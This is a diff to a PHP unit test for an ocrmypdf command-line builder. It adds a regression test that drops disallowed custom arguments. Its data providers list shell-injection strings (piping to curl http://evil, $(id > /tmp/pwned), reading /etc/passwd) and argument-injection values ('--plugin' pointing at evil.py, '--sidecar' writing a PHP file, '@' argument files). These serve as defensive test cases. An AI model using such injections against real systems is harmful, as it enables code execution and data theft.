@@ -74,10 +74,10 @@ class CommandLineUtilsTest extends TestCase {
 
 	public static function dataProvider_testCustomCliArgsAreLeftUnchanged(): array {
 		return [
-			['--dpi 300'],
+			['--image-dpi 300'],
 			['--output-type pdf'],
 			['--rotate-pages-threshold 8'],
-			['--user-words /tmp/words.txt'],
+			['--optimize=3 -O3 --deskew --clean -r'],
 		];
 	}
 
@@ -113,11 +113,11 @@ class CommandLineUtilsTest extends TestCase {
 		return [
 			['$(id > /tmp/pwned)', "'\$(id'"],
 			['`id`', "'`id`'"],
-			['--dpi 300 | curl http://evil', "'|'"],
-			['--dpi 300 & sleep 10', "'&'"],
-			['--dpi 300 && id', "'&&'"],
-			['--dpi 300 > /tmp/pwned', "'>'"],
-			['--dpi 300 < /etc/passwd', "'<'"],
+			['--image-dpi 300 | curl http://evil', "'|'"],
+			['--image-dpi 300 & sleep 10', "'&'"],
+			['--image-dpi 300 && id', "'&&'"],
+			['--image-dpi 300 > /tmp/pwned', "'>'"],
+			['--image-dpi 300 < /etc/passwd', "'<'"],
 			['x; id', "'x;'"],
 		];
 	}
@@ -127,14 +127,61 @@ class CommandLineUtilsTest extends TestCase {
 		$settings->method('getLanguages')->willReturn([]);
 		$settings->method('getOcrMode')->willReturn(WorkflowSettings::OCR_MODE_SKIP_TEXT);
 		$settings->method('getRemoveBackground')->willReturn(false);
-		$settings->method('getCustomCliArgs')->willReturn("--dpi 300\nid");
+		$settings->method('getCustomCliArgs')->willReturn("--image-dpi 300\nid");
 		$globalSettings = new GlobalSettings();
 
 		$result = $this->commandLineUtils->getCommandlineArgs($settings, $globalSettings);
 
 		// The newline is a token separator, so it never reaches the shell command string
 		$this->assertStringNotContainsString("\n", $result);
-		$this->assertStringEndsWith('--dpi 300 id', $result);
+		$this->assertStringEndsWith('--image-dpi 300 id', $result);
+	}
+
+	/**
+	 * Regression test for argument injection via `customCliArgs`: quoting prevents shell
+	 * injection, but some ocrmypdf options are dangerous on their own (e.g. '--plugin'
+	 * executes an arbitrary Python file, '--sidecar' writes to an arbitrary path, '@file'
+	 * reads further arguments from a file). As defense in depth for workflows stored before
+	 * these options were rejected by the settings validation, the custom arguments must be
+	 * dropped completely if any of them is not allowed.
+	 */
+	#[DataProvider('dataProvider_testDisallowedCustomCliArgs')]
+	public function testDisallowedCustomCliArgsAreDropped(string $customCliArgs, string $expectedDisallowedArgument): void {
+		$settings = $this->createMock(WorkflowSettings::class);
+		$settings->method('getLanguages')->willReturn([]);
+		$settings->method('getOcrMode')->willReturn(WorkflowSettings::OCR_MODE_SKIP_TEXT);
+		$settings->method('getRemoveBackground')->willReturn(false);
+		$settings->method('getCustomCliArgs')->willReturn($customCliArgs);
+		$globalSettings = new GlobalSettings();
+
+		$this->logger->expects($this->once())
+			->method('warning')
+			->with(
+				$this->stringContains('not allowed'),
+				$this->callback(fn (array $context) => ($context['argument'] ?? null) === $expectedDisallowedArgument)
+			);
+
+		$result = $this->commandLineUtils->getCommandlineArgs($settings, $globalSettings, '/tmp/sidecar.txt');
+
+		$this->assertSame('-q --skip-text --sidecar /tmp/sidecar.txt', $result);
+	}
+
+	public static function dataProvider_testDisallowedCustomCliArgs(): array {
+		return [
+			['--plugin /var/www/html/data/user/files/evil.py', '--plugin'],
+			['--plugin=/var/www/html/data/user/files/evil.py', '--plugin=/var/www/html/data/user/files/evil.py'],
+			['--plug /tmp/evil.py', '--plug'],
+			['--image-dpi 300 --sidecar /var/www/html/evil.php', '--sidecar'],
+			['@/var/www/html/data/user/files/args.txt', '@/var/www/html/data/user/files/args.txt'],
+			['--title @/tmp/args.txt', '@/tmp/args.txt'],
+			['--title "x" \'@/tmp/args.txt\'', '@/tmp/args.txt'],
+			['"--plugin" /tmp/evil.py', '--plugin'],
+			['--user-words /tmp/words.txt', '--user-words'],
+			['-k', '-k'],
+			['-rk', '-rk'],
+			['--jobs 256', '--jobs'],
+			['--', '--'],
+		];
 	}
 
 	public function testSidecarFilePathIsQuotedIfNecessary(): void {
